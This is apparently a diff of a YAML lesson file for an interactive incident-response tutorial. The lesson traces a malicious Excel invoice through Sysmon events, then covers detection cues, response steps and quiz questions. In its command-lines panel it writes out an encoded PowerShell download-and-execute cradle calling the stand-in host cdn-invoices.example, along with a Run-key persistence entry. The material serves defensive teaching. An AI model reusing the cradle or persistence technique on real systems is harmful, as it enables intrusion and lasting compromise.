@@ -1,10 +1,129 @@
-kind: linked-views
-budget_kb: 100
+title: The process tree
+sub: An invoice in Excel. Four processes later the laptop calls a stranger every minute.
+learn:
+- What events 1 3 11 13 and 22 record
+- How parent and child belong together
+- Which children are suspicious
+- How to read an encoded command
+nodes:
+  xl: sheet EXCEL.EXE
+  cmd: window cmd.exe
+  ps: code powershell
+  drop: bug syncsvc.exe
+  reg: key Run key
+  c2: globe 203.0.113.88
+links:
+- - xl
+  - cmd
+- - cmd
+  - ps
+- - ps
+  - drop
+- - ps
+  - reg
+- - drop
+  - c2
+docs:
+  c:
+    title: Command lines
+    mono: true
+    lines:
+    - EXCEL.EXE invoice.xlsm
+    - cmd.exe /c powershell -nop -w hidden -enc SQBFAFgA...
+    - 'decoded: IEX (New-Object Net.WebClient).DownloadString(''http://cdn-invoices.example/a.ps1'')'
+    - HKCU\...\Run  SyncService = C:\Users\ama\AppData\Roaming\syncsvc.exe
 steps:
-  - {en: "EXCEL.EXE opens invoice.xlsm."}
-  - {en: "cmd.exe child with encoded PowerShell."}
-  - {en: "powershell.exe: DNS 22 and network 3 to the download host."}
-  - {en: "File 11: syncsvc.exe; registry 13: Run key."}
-  - {en: "syncsvc.exe beacons every ~60 s."}
-text_alternative: true
-status: to-build
+- t: Excel opens
+  b: 'Event 1, process created. Parent: Explorer, because Ama double-clicked. Nothing unusual.'
+  'on':
+  - xl
+  - c!1
+  m:
+    Event: 1, process
+    Time: '10:41:03'
+- t: Excel starts a command window
+  b: Event 1 again, and the parent is EXCEL.EXE. A spreadsheet has no reason to do this. This single line is one of the best detections there is.
+  go:
+  - xl
+  - cmd
+  - event 1
+  bad:
+  - cmd
+  - c!2
+  m:
+    Event: 1, process
+    Parent: EXCEL.EXE
+- t: Hidden and encoded
+  b: '-w hidden: no window. -enc: the command is base64 in UTF-16LE. Decode it. It downloads a script and runs it straight from memory.'
+  go:
+  - cmd
+  - ps
+  - event 1
+  bad:
+  - ps
+  - c!3
+  m:
+    Decoded: IEX ... DownloadString
+- t: It asks for a name and connects
+  b: 'Event 22: powershell looks up cdn-invoices.example. Event 3: it connects to 203.0.113.88. Sysmon says which process did it. A firewall cannot.'
+  go:
+  - ps
+  - c2
+  - 22, then 3
+  bad: c2
+  m:
+    Events: 22 DNS, 3 network
+- t: It leaves something behind
+  b: 'Event 11: a file in AppData. Event 13: a Run key, so that it starts at every sign-in. Now it survives a restart.'
+  go:
+  - - ps
+    - drop
+    - event 11
+  - - ps
+    - reg
+    - event 13
+  bad:
+  - drop
+  - reg
+  - c!4
+  m:
+    Events: 11 file, 13 registry
+    Purpose: persistence
+- t: Every 60 seconds
+  b: syncsvc.exe calls the same address again and again. It is waiting for orders.
+  go:
+  - drop
+  - c2
+  - every 60 s
+  bad:
+  - drop
+  - c2
+  m:
+    Event: 3 again and again
+    Suspicion: beacon
+- t: What you do now
+  b: Isolate the laptop, block domain and address, search for the file's hash everywhere. Follow ProcessGuid and not the PID, since PIDs are used again.
+  bad:
+  - xl
+  - cmd
+  - ps
+  - drop
+  - reg
+  - c2
+  m:
+    First: isolate
+    Then: hunt for the hash
+try:
+- q: Which parent of powershell.exe is most suspicious?
+  a:
+  - explorer.exe
+  - WINWORD.EXE
+  - a signed update service
+  c: 1
+  w: Word does not need PowerShell to show a letter.
+- q: The PID 4120 appears twice on one day. Is it the same process?
+  a:
+  - 'Yes'
+  - Not necessarily. Compare the ProcessGuid
+  c: 1
+  w: Windows uses numbers again when a process has ended.
